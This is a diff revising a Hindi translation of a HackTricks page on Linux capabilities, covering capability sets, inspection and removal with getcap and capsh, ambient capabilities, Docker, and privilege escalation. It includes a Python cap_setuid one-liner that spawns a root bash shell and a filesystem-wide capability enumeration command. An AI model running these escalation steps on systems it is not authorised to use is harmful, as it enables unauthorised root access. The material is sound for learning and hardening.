@@ -1,69 +1,69 @@
-# Linux Capabilities
+# <span class="translation-source-anchor" id="linux-capabilities"></span>Linux क्षमताएँ
 
 {{#include ../../banners/hacktricks-training.md}}
 
-Linux capabilities **root privileges को छोटी, अलग-अलग इकाइयों में बाँटती हैं**, जिससे processes के पास privileges का एक subset हो सकता है। इससे बिना ज़रूरत full root privileges दिए जोखिम कम होते हैं।<sup>[[3]](#references)[[4]](#references)[[5]](#references)[[14]](#references)</sup>
+Linux क्षमताएँ **रूट विशेषाधिकारों को छोटी, अलग-अलग इकाइयों में बाँटती हैं**, जिससे प्रक्रियाओं को विशेषाधिकारों का एक उपसमुच्चय दिया जा सकता है। इससे अनावश्यक रूप से पूर्ण रूट विशेषाधिकार न देकर जोखिम कम होते हैं।<sup>[[3]](#references)[[4]](#references)[[5]](#references)[[14]](#references)</sup>
 
-### समस्या:
+### <span class="translation-source-anchor" id="the-problem"></span>समस्या:
 
-- सामान्य users के पास raw sockets खोलने या 1024 से कम वाले Internet ports को bind करने जैसे operations के लिए सीमित permissions होती हैं; capabilities full root privilege के बजाय केवल आवश्यक operation की अनुमति दे सकती हैं।<sup>[[14]](#references)</sup>
+- सामान्य उपयोगकर्ताओं के पास रॉ सॉकेट खोलने या 1024 से नीचे के इंटरनेट पोर्ट से जुड़ने जैसे कार्यों के लिए सीमित अनुमतियाँ होती हैं; क्षमताएँ पूर्ण रूट विशेषाधिकार देने के बजाय केवल आवश्यक कार्य की अनुमति दे सकती हैं।<sup>[[14]](#references)</sup>
 
-### Capability Sets:
+### <span class="translation-source-anchor" id="capability-sets"></span>क्षमता-समुच्चय:
 
-Linux हर thread के लिए ये capability sets उपलब्ध कराता है, और जब कोई process credentials बदलता है या किसी file को execute करता है, तो kernel इनकी पाबंदियाँ लागू करता है।<sup>[[14]](#references)</sup>
+Linux प्रति थ्रेड ये क्षमता-समुच्चय उपलब्ध कराता है, और जब कोई प्रक्रिया अपनी क्रेडेंशियल बदलती है या कोई फ़ाइल निष्पादित करती है, तो कर्नेल उनकी सीमाएँ लागू करता है।<sup>[[14]](#references)</sup>
 
-1. **Inherited (CapInh)**:
+1. **विरासत में मिला (CapInh)**:
 
-   - **उद्देश्य**: यह उन capabilities की पहचान करता है जो `execve()` के बाद permitted set में शामिल हो सकती हैं, जब executed file में इनसे मेल खाने वाली inheritable file capabilities हों।
-   - **कार्यप्रणाली**: Thread का inheritable set `execve()` के दौरान बना रहता है; यह अपने-आप उन capabilities को effective नहीं बनाता।
-   - **पाबंदियाँ**: इस set में capability जोड़ना permitted और bounding sets की सीमाओं के अधीन है।<sup>[[14]](#references)</sup>
+   - **उद्देश्य**: उन क्षमताओं की पहचान करता है जो `execve()` के बाद अनुमत समुच्चय में शामिल हो सकती हैं, बशर्ते निष्पादित फ़ाइल में उनसे मेल खाने वाली विरासत योग्य फ़ाइल क्षमताएँ हों।
+   - **कार्यप्रणाली**: थ्रेड का विरासत योग्य समुच्चय `execve()` के दौरान बना रहता है; यह अपने आप उन क्षमताओं को प्रभावी नहीं बनाता।
+   - **प्रतिबंध**: इस समुच्चय में क्षमता जोड़ना अनुमत और बाउंडिंग समुच्चयों से सीमित होता है।<sup>[[14]](#references)</sup>
 
-2. **Effective (CapEff)**:
+2. **प्रभावी (CapEff)**:
 
-   - **उद्देश्य**: यह उन वास्तविक capabilities को दर्शाता है जिनका process किसी भी समय उपयोग कर रहा है।
-   - **कार्यप्रणाली**: यह capabilities का वह set है जिसे kernel विभिन्न operations की अनुमति देने के लिए जाँचता है। Files के लिए, यह set एक flag हो सकता है जो बताता है कि file की permitted capabilities को effective माना जाना है या नहीं।
-   - **महत्व**: तत्काल privilege checks के लिए effective set अहम है; यह capabilities का सक्रिय set है जिसका process उपयोग कर सकता है।
+   - **उद्देश्य**: उन वास्तविक क्षमताओं को दर्शाता है जिनका कोई प्रक्रिया किसी भी समय उपयोग कर रही होती है।
+   - **कार्यप्रणाली**: यह क्षमताओं का वह समुच्चय है जिसे कर्नेल विभिन्न कार्यों की अनुमति देने के लिए जाँचता है। फ़ाइलों के लिए, यह समुच्चय एक फ़्लैग हो सकता है, जो बताता है कि फ़ाइल की अनुमत क्षमताओं को प्रभावी माना जाए या नहीं।
+   - **महत्त्व**: त्वरित विशेषाधिकार जाँच के लिए प्रभावी समुच्चय अत्यंत महत्त्वपूर्ण है; यह क्षमताओं का सक्रिय समुच्चय है जिसका उपयोग कोई प्रक्रिया कर सकती है।
 
-3. **Permitted (CapPrm)**:
+3. **अनुमत (CapPrm)**:
 
-   - **उद्देश्य**: यह उन capabilities का अधिकतम set तय करता है जो किसी process के पास हो सकती हैं।
-   - **कार्यप्रणाली**: कोई process permitted set से capability को अपने effective set में ला सकता है, जिससे उसे उस capability का उपयोग करने की क्षमता मिलती है। वह अपने permitted set से capabilities हटा भी सकता है।
-   - **सीमा**: अगर इस set से कोई capability हटा दी जाती है, तो उसे आम तौर पर उस capability को देने वाली file या किसी अन्य privileged transition को execute किए बिना वापस नहीं पाया जा सकता।<sup>[[14]](#references)</sup>
+   - **उद्देश्य**: उन क्षमताओं का अधिकतम समुच्चय निर्धारित करता है जो किसी प्रक्रिया के पास हो सकती हैं।
+   - **कार्यप्रणाली**: कोई प्रक्रिया अनुमत समुच्चय से किसी क्षमता को अपने प्रभावी समुच्चय में ला सकती है, जिससे उसे उस क्षमता का उपयोग करने की अनुमति मिलती है। वह अपने अनुमत समुच्चय से क्षमताएँ हटा भी सकती है।
+   - **सीमा**: यदि इस समुच्चय से कोई क्षमता हटा दी जाती है, तो आम तौर पर उसे तब तक वापस नहीं पाया जा सकता, जब तक कि उसे प्रदान करने वाली फ़ाइल निष्पादित न की जाए या कोई अन्य विशेषाधिकारयुक्त परिवर्तन न हो।<sup>[[14]](#references)</sup>
 
-4. **Bounding (CapBnd)**:
+4. **बाउंडिंग (CapBnd)**:
 
-   - **उद्देश्य**: यह उन capabilities को सीमित करता है जो process `execve()` के दौरान किसी file से पा सकता है और जिन्हें अपने inheritable set में जोड़ सकता है।
-   - **कार्यप्रणाली**: यह set `fork()` के दौरान inherited और `execve()` के दौरान बना रहता है; caller के पास `CAP_SETPCAP` होने पर इसमें से capabilities हटाई जा सकती हैं।
-   - **उपयोग**: इस set से गैर-ज़रूरी capabilities हटाने से बाद में privileges हासिल करने की क्षमता सीमित होती है।<sup>[[14]](#references)</sup>
+   - **उद्देश्य**: `execve()` के दौरान किसी प्रक्रिया द्वारा फ़ाइल से प्राप्त की जा सकने वाली क्षमताओं और उसके विरासत योग्य समुच्चय में जोड़ी जा सकने वाली क्षमताओं को सीमित करता है।
+   - **कार्यप्रणाली**: यह समुच्चय `fork()` के दौरान विरासत में मिलता है और `execve()` के दौरान बना रहता है; यदि कॉल करने वाले के पास `CAP_SETPCAP` हो, तो इसमें से क्षमताएँ हटाई जा सकती हैं।
+   - **उपयोग का मामला**: इस समुच्चय से अनावश्यक क्षमताएँ हटाने से बाद में विशेषाधिकार प्राप्त करने की संभावना सीमित होती है।<sup>[[14]](#references)</sup>
 
-5. **Ambient (CapAmb)**:
-   - **उद्देश्य**: यह चुनी हुई capabilities को किसी गैर-privileged program के `execve()` के बाद भी permitted और effective बने रहने देता है।
-   - **कार्यप्रणाली**: जब executed file privileged न हो, तब ambient capabilities नए permitted और effective sets में जोड़ दी जाती हैं।
-   - **पाबंदियाँ**: कोई capability ambient तभी हो सकती है, जब वह permitted और inheritable—दोनों sets में मौजूद हो; set-user-ID/set-group-ID file या capabilities वाली file execute करने पर ambient set साफ़ हो जाता है।<sup>[[8]](#references)[[9]](#references)[[14]](#references)</sup>
+5. **एम्बिएंट (CapAmb)**:
+   - **उद्देश्य**: चयनित क्षमताओं को किसी गैर-विशेषाधिकारयुक्त प्रोग्राम के `execve()` के दौरान अनुमत और प्रभावी बनाए रखता है।
+   - **कार्यक्षमता**: जब निष्पादित फ़ाइल विशेषाधिकार-प्राप्त नहीं होती, तो एम्बिएंट क्षमताएँ नए अनुमत और प्रभावी सेटों में जोड़ दी जाती हैं।
+   - **प्रतिबंध**: कोई क्षमता तभी एम्बिएंट हो सकती है, जब वह अनुमत और इनहेरिटेबल—दोनों सेटों में मौजूद हो; सेट-यूज़र-ID/सेट-ग्रुप-ID फ़ाइल या क्षमताओं वाली फ़ाइल निष्पादित करने पर एम्बिएंट सेट साफ़ हो जाता है।<sup>[[8]](#references)[[9]](#references)[[14]](#references)</sup>
 
-## Processes और Binaries की Capabilities
+## <span class="translation-source-anchor" id="processes--binaries-capabilities"></span>प्रक्रियाएँ और बाइनरी क्षमताएँ
 
-### Processes की Capabilities
+### <span class="translation-source-anchor" id="processes-capabilities"></span>प्रक्रियाओं की क्षमताएँ
 
-किसी खास process की capabilities देखने के लिए, /proc directory में मौजूद **status** file का उपयोग करें। इसमें अधिक जानकारी होती है, इसलिए आइए इसे केवल Linux capabilities से जुड़ी जानकारी तक सीमित रखें।\
-ध्यान दें कि सभी running processes के लिए capability की जानकारी हर thread के आधार पर रखी जाती है, जबकि file capabilities `security.capability` extended attributes में संग्रहीत होती हैं।<sup>[[14]](#references)[[15]](#references)</sup>
+किसी विशिष्ट प्रक्रिया की क्षमताएँ देखने के लिए /proc डायरेक्टरी में मौजूद **status** फ़ाइल का उपयोग करें। इसमें अधिक विवरण होते हैं, इसलिए आइए इसे केवल Linux क्षमताओं से संबंधित जानकारी तक सीमित रखें।\
+ध्यान दें कि सभी चल रही प्रक्रियाओं के लिए क्षमता की जानकारी प्रति थ्रेड रखी जाती है, जबकि फ़ाइल क्षमताएँ `security.capability` विस्तारित विशेषताओं में संग्रहीत होती हैं।<sup>[[14]](#references)[[15]](#references)</sup>
 
-आप /usr/include/linux/capability.h में परिभाषित capabilities देख सकते हैं।
+आप क्षमताओं की परिभाषाएँ /usr/include/linux/capability.h में पा सकते हैं
 
-आप `cat /proc/self/status` या `capsh --print` से मौजूदा process की capabilities देख सकते हैं, और दूसरे processes की capabilities `/proc/<pid>/status` में देख सकते हैं।<sup>[[15]](#references)[[26]](#references)</sup>
+आप वर्तमान प्रक्रिया की क्षमताएँ `cat /proc/self/status` में या `capsh --print` से देख सकते हैं, और अन्य प्रक्रियाओं की क्षमताएँ `/proc/<pid>/status` में देख सकते हैं।<sup>[[15]](#references)[[26]](#references)</sup>
 
 ```bash
 cat /proc/1234/status | grep Cap
 cat /proc/$$/status | grep Cap #This will print the capabilities of the current process
 ```
 
-यह command अधिकांश systems पर capabilities की पाँच lines लौटाना चाहिए।<sup>[[15]](#references)</sup>
+अधिकांश सिस्टम पर यह कमांड क्षमताओं की पाँच पंक्तियाँ दिखाएगा।<sup>[[15]](#references)</sup>
 
-- CapInh = Inherited capabilities
-- CapPrm = Permitted capabilities
-- CapEff = Effective capabilities
-- CapBnd = Bounding set
-- CapAmb = Ambient capabilities set
+- CapInh = विरासत में मिली क्षमताएँ
+- CapPrm = अनुमत क्षमताएँ
+- CapEff = प्रभावी क्षमताएँ
+- CapBnd = बाउंडिंग सेट
+- CapAmb = एम्बिएंट क्षमताओं का सेट
 
 ```bash
 #These are the typical capabilities of a root owned process (all)
@@ -74,14 +74,14 @@ CapBnd: 0000003fffffffff
 CapAmb: 0000000000000000
 ```
 
-ये hexadecimal संख्याएँ समझ में नहीं आतीं। `capsh` utility का उपयोग करके, हम इन्हें capability names में decode कर सकते हैं।<sup>[[26]](#references)</sup>
+ये हेक्साडेसिमल संख्याएँ समझ में नहीं आतीं। `capsh` उपयोगिता की मदद से हम इन्हें क्षमता के नामों में डिकोड कर सकते हैं।<sup>[[26]](#references)</sup>
 
 ```bash
 capsh --decode=0000003fffffffff
 0x0000003fffffffff=cap_chown,cap_dac_override,cap_dac_read_search,cap_fowner,cap_fsetid,cap_kill,cap_setgid,cap_setuid,cap_setpcap,cap_linux_immutable,cap_net_bind_service,cap_net_broadcast,cap_net_admin,cap_net_raw,cap_ipc_lock,cap_ipc_owner,cap_sys_module,cap_sys_rawio,cap_sys_chroot,cap_sys_ptrace,cap_sys_pacct,cap_sys_admin,cap_sys_boot,cap_sys_nice,cap_sys_resource,cap_sys_time,cap_sys_tty_config,cap_mknod,cap_lease,cap_audit_write,cap_audit_control,cap_setfcap,cap_mac_override,cap_mac_admin,cap_syslog,cap_wake_alarm,cap_block_suspend,37
 ```
 
-अब `ping` द्वारा इस्तेमाल की जाने वाली **capabilities** की जाँच करते हैं:
+अब देखते हैं कि `ping` कौन-सी **क्षमताएँ** इस्तेमाल करता है:
 
 ```bash
 cat /proc/9491/status | grep Cap
@@ -95,13 +95,13 @@ capsh --decode=0000000000003000
 0x0000000000003000=cap_net_admin,cap_net_raw
 ```
 
-हालाँकि यह काम करता है, लेकिन एक और आसान तरीका है। किसी चल रही process की capabilities देखने के लिए, **getpcaps** tool के बाद उसका process ID (PID) दें; यह process IDs की सूची भी स्वीकार करता है।<sup>[[22]](#references)</sup>
+हालाँकि यह काम करता है, लेकिन एक और आसान तरीका भी है। चल रही प्रक्रिया की क्षमताएँ देखने के लिए, **getpcaps** टूल के बाद उसका प्रक्रिया ID (PID) दें; यह प्रक्रिया ID की सूची भी स्वीकार करता है।<sup>[[22]](#references)</sup>
 
 ```bash
 getpcaps 1234
 ```
 
-`tcpdump` को नेटवर्क स्निफ़ करने के लिए binary को `cap_net_admin` और `cap_net_raw` देने के बाद इसकी capabilities जाँचें (`tcpdump` process 9562 में चल रहा है)।<sup>[[22]](#references)[[25]](#references)</sup>
+नेटवर्क की निगरानी के लिए बाइनरी `cap_net_admin` और `cap_net_raw` देने के बाद `tcpdump` की क्षमताएँ देखते हैं (`tcpdump` प्रक्रिया 9562 में चल रहा है)।<sup>[[22]](#references)[[25]](#references)</sup>
 
 ```bash
 #The following command give tcpdump the needed capabilities to sniff traffic
@@ -121,48 +121,48 @@ $ capsh --decode=0000000000003000
 0x0000000000003000=cap_net_admin,cap_net_raw
 ```
 
-जैसा कि आप देख सकते हैं, capabilities किसी process की जाँच करने के दोनों तरीकों के परिणामों से मेल खाती हैं। `getpcaps` टूल किसी target process की capabilities क्वेरी करने के लिए libcap का उपयोग करता है और उन्हें टेक्स्ट रूप में प्रिंट करता है; यह एक या अधिक PIDs स्वीकार करता है।<sup>[[22]](#references)</sup>
+जैसा कि आप देख सकते हैं, क्षमताएँ किसी प्रक्रिया का निरीक्षण करने के दोनों तरीकों के परिणामों से मेल खाती हैं। `getpcaps` टूल किसी लक्षित प्रक्रिया की क्षमताओं के बारे में पूछताछ करने के लिए libcap का उपयोग करता है और उन्हें पाठ के रूप में दिखाता है; यह एक या अधिक PID स्वीकार करता है।<sup>[[22]](#references)</sup>
 
-### Binaries की Capabilities
+### <span class="translation-source-anchor" id="binaries-capabilities"></span>बाइनरी की क्षमताएँ
 
-Binaries में file capabilities हो सकती हैं, जो execution के दौरान लागू होती हैं। उदाहरण के लिए, किसी `ping` binary में `cap_net_raw` capability हो सकती है।<sup>[[14]](#references)</sup>
+बाइनरी में फ़ाइल क्षमताएँ हो सकती हैं, जो निष्पादन के दौरान लागू होती हैं। उदाहरण के लिए, `ping` बाइनरी में `cap_net_raw` क्षमता हो सकती है।<sup>[[14]](#references)</sup>
 
 ```bash
 getcap /usr/bin/ping
 /usr/bin/ping = cap_net_raw+ep
 ```
 
-आप `getcap -r` का उपयोग करके **capabilities वाले binaries** खोज सकते हैं।<sup>[[23]](#references)</sup>
+`getcap -r` का उपयोग करके आप **क्षमताओं वाली बाइनरी खोज सकते हैं**।<sup>[[23]](#references)</sup>
 
 ```bash
 getcap -r / 2>/dev/null
 ```
 
-### capsh से capabilities हटाना
+### <span class="translation-source-anchor" id="dropping-capabilities-with-capsh"></span>capsh से क्षमताएँ हटाना
 
-यदि हम prevailing bounding set से `CAP_NET_RAW` हटा दें, तो जिस प्रोग्राम को इस capability की आवश्यकता है, वह अब इसका उपयोग नहीं कर पाएगा।<sup>[[26]](#references)</sup>
+यदि हम प्रचलित बाउंडिंग सेट से `CAP_NET_RAW` हटा दें, तो जिस प्रोग्राम को इस क्षमता की ज़रूरत है, वह अब इसका उपयोग नहीं कर पाएगा।<sup>[[26]](#references)</sup>
 
 ```bash
 capsh --drop=cap_net_raw --print -- -c "tcpdump"
 ```
 
-_capsh_ के आउटपुट के अलावा, _tcpdump_ कमांड को भी एक त्रुटि दिखानी चाहिए।
+_capsh_ के आउटपुट के अलावा, _tcpdump_ कमांड को भी एक त्रुटि देनी चाहिए।
 
-> /bin/bash: /usr/sbin/tcpdump: Operation not permitted
+> /bin/bash: /usr/sbin/tcpdump: अनुमति नहीं है
 
-इस त्रुटि से पता चलता है कि `CAP_NET_RAW` को bounding set से हटाने के बाद, `tcpdump` अनुरोधित file capability के साथ execute नहीं हो सकता।
+इस त्रुटि से पता चलता है कि बाउंडिंग सेट से `CAP_NET_RAW` हटाए जाने के बाद, `tcpdump` अनुरोधित फ़ाइल क्षमता के साथ निष्पादित नहीं हो सकता।
 
-### Capabilities हटाएँ
+### <span class="translation-source-anchor" id="remove-capabilities"></span>क्षमताएँ हटाना
 
-आप `setcap -r` से किसी फ़ाइल की capabilities हटा सकते हैं।<sup>[[25]](#references)</sup>
+आप `setcap -r` से किसी फ़ाइल की क्षमताएँ हटा सकते हैं।<sup>[[25]](#references)</sup>
 
 ```bash
 setcap -r </path/to/binary>
 ```
 
-## User Capabilities
+## <span class="translation-source-anchor" id="user-capabilities"></span>उपयोगकर्ता क्षमताएँ
 
-Linux login user को सीधे file capabilities असाइन नहीं करता, लेकिन `pam_cap` PAM module, authenticated sessions के लिए `/etc/security/capability.conf` का उपयोग करके inheritable capabilities सेट कर सकता है।<sup>[[16]](#references)</sup> हर entry, comma-separated capability names या numbers को एक या अधिक usernames से मैप करती है।<sup>[[17]](#references)</sup>
+Linux किसी लॉगिन उपयोगकर्ता को सीधे फ़ाइल क्षमताएँ नहीं देता, लेकिन `pam_cap` PAM मॉड्यूल, प्रमाणित सत्रों के लिए `/etc/security/capability.conf` का उपयोग करके इनहेरिट की जा सकने वाली क्षमताएँ सेट कर सकता है।<sup>[[16]](#references)</sup> प्रत्येक प्रविष्टि में अल्पविराम से अलग किए गए क्षमता नामों या संख्याओं को एक या अधिक उपयोगकर्ता नामों से जोड़ा जाता है।<sup>[[17]](#references)</sup>
 फ़ाइल का उदाहरण:
 
 ```bash
@@ -179,9 +179,9 @@ cap_net_admin,cap_net_raw    jrnetadmin
 cap_sys_admin,22,25          jrsysadmin
 ```
 
-## Environment Capabilities
+## <span class="translation-source-anchor" id="environment-capabilities"></span>पर्यावरण क्षमताएँ
 
-निम्नलिखित प्रोग्राम को compile करने से **ऐसे environment के अंदर bash shell spawn करना संभव हो जाता है जो capabilities प्रदान करता है**।<sup>[[14]](#references)</sup>
+निम्नलिखित प्रोग्राम को संकलित करने से ऐसा वातावरण तैयार करना संभव होता है जो **क्षमताएँ प्रदान करते हुए उसमें बैश शेल शुरू करता है**।<sup>[[14]](#references)</sup>
 
 ```c:ambient.c
 /*
@@ -279,7 +279,7 @@ sudo setcap cap_setpcap,cap_net_raw,cap_net_admin,cap_sys_nice+eip ambient
 ./ambient /bin/bash
 ```
 
-compiled ambient binary द्वारा executed **bash** के अंदर, **new capabilities** को देखा जा सकता है (एक regular user के पास "current" section में कोई capability नहीं होगी).<sup>[[14]](#references)</sup>
+**कंपाइल किए गए एम्बिएंट बाइनरी द्वारा निष्पादित बैश** के भीतर, **नई क्षमताएँ** देखी जा सकती हैं (एक सामान्य उपयोगकर्ता के पास “वर्तमान” अनुभाग में कोई क्षमता नहीं होगी)।<sup>[[14]](#references)</sup>
 
 ```bash
 capsh --print
@@ -287,15 +287,15 @@ Current: = cap_net_admin,cap_net_raw,cap_sys_nice+eip
 ```
 
 > [!CAUTION]
-> आप **केवल वही capabilities जोड़ सकते हैं जो permitted और inheritable, दोनों sets में मौजूद हों।**<sup>[[14]](#references)</sup>
+> आप **केवल वही क्षमताएँ जोड़ सकते हैं जो** अनुमत और इनहेरिट की जा सकने वाली—दोनों सेटों में मौजूद हों।<sup>[[14]](#references)</sup>
 
-### Capability-aware/Capability-dumb binaries
+### <span class="translation-source-anchor" id="capability-awarecapability-dumb-binaries"></span>क्षमता-सजग/क्षमता-अनभिज्ञ बाइनरी
 
-Capability-dumb binary ऐसा प्रोग्राम होता है जिसमें file capabilities होती हैं, लेकिन उन्हें manage करने के लिए वह libcap का इस्तेमाल नहीं करता। यदि उसका file effective bit set है, तो kernel process के effective set में file की permitted capabilities enable कर देता है; यदि process को सभी permitted capabilities नहीं मिली हों, तो execution fail हो सकता है।<sup>[[14]](#references)</sup>
+क्षमता-अनभिज्ञ बाइनरी वह प्रोग्राम है जिसमें फ़ाइल क्षमताएँ होती हैं, लेकिन वह उन्हें प्रबंधित करने के लिए libcap का उपयोग नहीं करता। यदि उसका फ़ाइल effective बिट सेट है, तो कर्नेल फ़ाइल की अनुमत क्षमताओं को प्रक्रिया के effective सेट में सक्षम कर देता है; यदि प्रक्रिया को सभी अनुमत क्षमताएँ प्राप्त नहीं हुईं, तो निष्पादन विफल हो सकता है।<sup>[[14]](#references)</sup>
 
-## Service Capabilities
+## <span class="translation-source-anchor" id="service-capabilities"></span>सेवा क्षमताएँ
 
-Root के रूप में चलने वाली system service के पास व्यापक capabilities बनी रह सकती हैं, जब तक कि उसका execution environment उन्हें सीमित न करे। systemd unit में, `User=` service user चुनता है और `AmbientCapabilities=` execute किए गए process के ambient set में नामित capabilities जोड़ता है।<sup>[[18]](#references)</sup>
+रूट के रूप में चलने वाली सिस्टम सेवा व्यापक क्षमताएँ बनाए रख सकती है, जब तक कि उसका निष्पादन वातावरण उन्हें सीमित न करे। systemd यूनिट में, `User=` सेवा उपयोगकर्ता चुनता है और `AmbientCapabilities=` निष्पादित प्रक्रिया के एम्बिएंट सेट में नामित क्षमताएँ जोड़ता है।<sup>[[18]](#references)</sup>
 
 ```bash
 [Service]
@@ -303,9 +303,9 @@ User=bob
 AmbientCapabilities=CAP_NET_BIND_SERVICE
 ```
 
-## Docker Containers में Capabilities
+## <span class="translation-source-anchor" id="capabilities-in-docker-containers"></span>Docker कंटेनरों में क्षमताएँ
 
-Docker containers को एक default capability set के साथ शुरू करता है, जिसे `--cap-add` और `--cap-drop` से बदला जा सकता है; `amicontained` से किसी container की जाँच की जा सकती है।<sup>[[19]](#references)[[24]](#references)</sup>
+Docker कंटेनर को क्षमताओं के एक डिफ़ॉल्ट सेट के साथ शुरू करता है, जिसे `--cap-add` और `--cap-drop` से बदला जा सकता है; उदाहरण कंटेनर की जाँच `amicontained` से की जा सकती है।<sup>[[19]](#references)[[24]](#references)</sup>
 
 ```bash
 docker run --rm -it  r.j3ss.co/amicontained bash
@@ -322,11 +322,11 @@ docker run --rm -it --cap-add=ALL r.j3ss.co/amicontained bash
 docker run --rm -it  --cap-drop=ALL --cap-add=SYS_PTRACE r.j3ss.co/amicontained bash
 ```
 
-## Privesc/Container Escape
+## <span class="translation-source-anchor" id="privesccontainer-escape"></span>विशेषाधिकार-वृद्धि/कंटेनर से पलायन
 
-Capabilities तब उपयोगी होते हैं जब आप **privileged operations करने के बाद अपनी प्रक्रियाओं को प्रतिबंधित करना चाहते हैं** (जैसे chroot सेट करने और socket से bind करने के बाद)। हालांकि, उन्हें malicious commands या arguments देकर exploit किया जा सकता है, जिन्हें फिर root के रूप में चलाया जाता है।<sup>[[2]](#references)</sup>
+क्षमताएँ तब उपयोगी होती हैं जब आप **विशेषाधिकार वाले कार्य करने के बाद अपनी प्रक्रियाओं को सीमित करना चाहते हैं** (उदाहरण के लिए, chroot सेट अप करने और किसी सॉकेट से बाइंड करने के बाद)। हालांकि, उन्हें दुर्भावनापूर्ण कमांड या आर्ग्युमेंट देकर उनका दुरुपयोग किया जा सकता है, जिन्हें फिर रूट के रूप में चलाया जाता है।<sup>[[2]](#references)</sup>
 
-आप `setcap` से प्रोग्राम पर file capabilities लागू कर सकते हैं और `getcap` से उन्हें query कर सकते हैं।<sup>[[23]](#references)[[25]](#references)</sup>
+आप `setcap` से प्रोग्रामों पर फ़ाइल क्षमताएँ लागू कर सकते हैं और `getcap` से उनकी जाँच कर सकते हैं।<sup>[[23]](#references)[[25]](#references)</sup>
 
 ```bash
 #Set Capability
@@ -337,17 +337,17 @@ getcap /sbin/ping
 /sbin/ping = cap_net_raw+ep
 ```
 
-file-capability text में, `+ep` नामित capability को effective और permitted sets में बढ़ाता है; `-` चुने गए flags को घटाता है।<sup>[[21]](#references)</sup>
+फ़ाइल-कैपेबिलिटी टेक्स्ट में, `+ep` नामित कैपेबिलिटी को प्रभावी और अनुमत सेट में जोड़ता है; `-` चुने गए फ़्लैग हटाता है।<sup>[[21]](#references)</sup>
 
-किसी system या folder में capabilities वाले programs की पहचान करने के लिए, `getcap -r` का उपयोग करें।<sup>[[23]](#references)</sup>
+सिस्टम या फ़ोल्डर में कैपेबिलिटी वाले प्रोग्राम खोजने के लिए, `getcap -r` का उपयोग करें।<sup>[[23]](#references)</sup>
 
 ```bash
 getcap -r / 2>/dev/null
 ```
 
-### Exploitation का उदाहरण
+### <span class="translation-source-anchor" id="exploitation-example"></span>एक्सप्लॉइटेशन का उदाहरण
 
-निम्नलिखित उदाहरण में `/usr/bin/python2.6` binary को privesc के लिए vulnerable पाया गया है:
+निम्नलिखित उदाहरण में, बाइनरी `/usr/bin/python2.6` को प्रिविलेज एस्केलेशन के प्रति असुरक्षित पाया गया है:
 
 ```bash
 setcap cap_setuid+ep /usr/bin/python2.7
@@ -357,7 +357,7 @@ setcap cap_setuid+ep /usr/bin/python2.7
 /usr/bin/python2.7 -c 'import os; os.setuid(0); os.system("/bin/bash");'
 ```
 
-**Capabilities** जो `tcpdump` को **किसी भी उपयोगकर्ता को packets sniff करने की अनुमति देने** के लिए चाहिए:
+`tcpdump` को **किसी भी उपयोगकर्ता को पैकेट सूँघने की अनुमति देने** के लिए आवश्यक **कैपेबिलिटी**:
 
 ```bash
 setcap cap_net_raw,cap_net_admin=eip /usr/sbin/tcpdump
@@ -365,24 +365,24 @@ getcap /usr/sbin/tcpdump
 /usr/sbin/tcpdump = cap_net_admin,cap_net_raw+eip
 ```
 
-### छोड़े गए capability नाम का विशेष मामला
+### <span class="translation-source-anchor" id="the-special-case-of-an-omitted-capability-name"></span>कैपेबिलिटी का नाम छोड़ देने का विशेष मामला
 
-libcap के text format में, `getcap myelf` का `myelf =ep` रिपोर्ट करना मतलब है कि **सभी capabilities** effective और permitted चिह्नित हैं, जो executing process के bounding set, user namespace और अन्य execution restrictions के अधीन हैं। खाली file capability set `myelf =` होता है (जिसमें `e` या `p` नहीं होता); यह ऐसी file से अलग है जिसमें कोई capability attribute नहीं है। `=ep` file अपने-आप process UID को root में नहीं बदलती, लेकिन `CAP_DAC_READ_SEARCH` या `CAP_DAC_OVERRIDE` का उपयोग कर सकने वाला program ऐसी files पढ़ सकता है जिन्हें उसकी Unix UID अन्यथा नहीं पढ़ सकती। किसी file-read path को privileged मानने से पहले वास्तविक executable का file mode, namespace और effective capabilities सत्यापित करें। libcap का [capability text format](https://man7.org/linux/man-pages/man7/cap_text_formats.7.html) और [empty-value behavior](https://man7.org/linux/man-pages/man8/getcap.8.html) देखें।<sup>[[14]](#references)</sup>
+libcap के टेक्स्ट फ़ॉर्मैट में, यदि `getcap myelf` से `myelf =ep` रिपोर्ट होता है, तो इसका अर्थ है कि **सभी कैपेबिलिटी** प्रभावी और अनुमत के रूप में चिह्नित हैं; यह चल रही प्रक्रिया के बाउंडिंग सेट, यूज़र नेमस्पेस और अन्य निष्पादन प्रतिबंधों के अधीन है। खाली फ़ाइल कैपेबिलिटी सेट `myelf =` है (जिसमें `e` या `p` नहीं होता); यह उस फ़ाइल से अलग है जिसमें कोई कैपेबिलिटी एट्रिब्यूट न हो। `=ep` फ़ाइल अपने-आप प्रक्रिया के UID को root में नहीं बदलती, लेकिन `CAP_DAC_READ_SEARCH` या `CAP_DAC_OVERRIDE` का उपयोग कर सकने वाला प्रोग्राम ऐसी फ़ाइलें पढ़ सकता है जिन्हें उसकी Unix UID अन्यथा नहीं पढ़ सकती। किसी प्रोग्राम के इनपुट विकल्पों को विशेषाधिकार प्राप्त फ़ाइल-पठन का रास्ता मानने से पहले, वास्तविक निष्पादन योग्य फ़ाइल का मोड, नेमस्पेस और प्रभावी कैपेबिलिटी जाँच लें। libcap का [कैपेबिलिटी टेक्स्ट फ़ॉर्मैट](https://man7.org/linux/man-pages/man7/cap_text_formats.7.html) और [खाली मान का व्यवहार](https://man7.org/linux/man-pages/man8/getcap.8.html) देखें।<sup>[[14]](#references)</sup>
 
 ## CAP_SYS_ADMIN
 
-**[`CAP_SYS_ADMIN`](https://man7.org/linux/man-pages/man7/capabilities.7.html)** एक अत्यंत शक्तिशाली Linux capability है, जिसे अक्सर इसकी व्यापक **administrative privileges** के कारण लगभग root-स्तर के बराबर माना जाता है। इन privileges में devices mount करना या kernel features में बदलाव करना शामिल है। पूरे systems का simulation करने वाले containers के लिए यह अनिवार्य हो सकती है, लेकिन **`CAP_SYS_ADMIN` गंभीर security चुनौतियाँ पैदा करती है**, खासकर containerized environments में, क्योंकि इससे privilege escalation और system compromise हो सकता है। इसलिए, इसके उपयोग की कड़ी security जाँच और सावधानीपूर्वक management आवश्यक है। **principle of least privilege** का पालन करने और attack surface को कम करने के लिए application-specific containers में इस capability को हटाने को प्राथमिकता दें।<sup>[[14]](#references)</sup>
